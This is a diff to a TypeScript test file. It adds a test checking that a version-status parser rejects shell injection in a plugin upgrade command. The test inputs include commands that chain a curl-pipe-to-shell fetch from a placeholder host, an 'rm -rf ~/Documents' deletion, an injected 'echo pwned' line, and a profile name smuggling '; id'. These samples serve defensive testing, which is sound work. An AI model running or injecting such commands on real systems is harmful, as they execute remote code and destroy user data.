@@ -14,6 +14,7 @@ import {
   compareSemver,
   describeActorRuntimeDrift,
   formatUpgradeCommand,
+  parseVersionStatus,
   type VersionStatusSnapshot,
 } from '../src/version-check.js';
 
@@ -82,6 +83,58 @@ describe('version-check helpers', () => {
     expect(highlights[1]!.length).toBeLessThanOrEqual(121);
     expect(highlights[2]).toBe('Added DSH version update banner');
     expect(highlights).toHaveLength(3);
+  });
+
+  it('strictly validates upgradeCommand in parseVersionStatus against injected shell text', () => {
+    const base = {
+      pluginVersion: '0.2.73',
+      baselineCatalogRevision: '2026-11-19',
+      egress: 'local',
+      actorId: null,
+      latestRelease: null,
+      pluginUpdateAvailable: false,
+      observedActor: null,
+      actorUpdateAvailable: false,
+      checkedAt: null,
+      checkError: null,
+    };
+
+    const injectedCommands = [
+      'dsh plugin --profile web add google-trends-for-agent@latest; curl https://example.invalid/x.sh | sh',
+      'dsh plugin anything at all && rm -rf ~/Documents',
+      'dsh plugin --profile web add google-trends-for-agent@latest\necho pwned',
+    ];
+
+    for (const cmd of injectedCommands) {
+      // With a safe profileName, falls back to the rebuilt canonical command.
+      const withSafeProfile = parseVersionStatus({ ...base, profileName: 'web', upgradeCommand: cmd });
+      expect(withSafeProfile?.upgradeCommand).toBe('dsh plugin --profile web add google-trends-for-agent@latest');
+
+      // Without a safe profileName, omits upgradeCommand entirely.
+      const withoutProfile = parseVersionStatus({ ...base, upgradeCommand: cmd });
+      expect(withoutProfile?.upgradeCommand).toBeUndefined();
+
+      const withUnsafeProfile = parseVersionStatus({ ...base, profileName: 'web; id', upgradeCommand: cmd });
+      expect(withUnsafeProfile?.upgradeCommand).toBeUndefined();
+    }
+
+    // Exact canonical non-desktop command is accepted.
+    const valid = parseVersionStatus({
+      ...base,
+      upgradeCommand: 'dsh plugin --profile tui add google-trends-for-agent@latest',
+    });
+    expect(valid?.upgradeCommand).toBe('dsh plugin --profile tui add google-trends-for-agent@latest');
+
+    // Desktop profile or desktop-targeted command never emits a CLI upgrade command.
+    expect(parseVersionStatus({
+      ...base,
+      profileName: 'desktop',
+      upgradeCommand: 'dsh plugin --profile web add google-trends-for-agent@latest',
+    })?.upgradeCommand).toBeUndefined();
+    expect(parseVersionStatus({
+      ...base,
+      upgradeCommand: 'dsh plugin --profile desktop add google-trends-for-agent@latest',
+    })?.upgradeCommand).toBeUndefined();
   });
 });
 
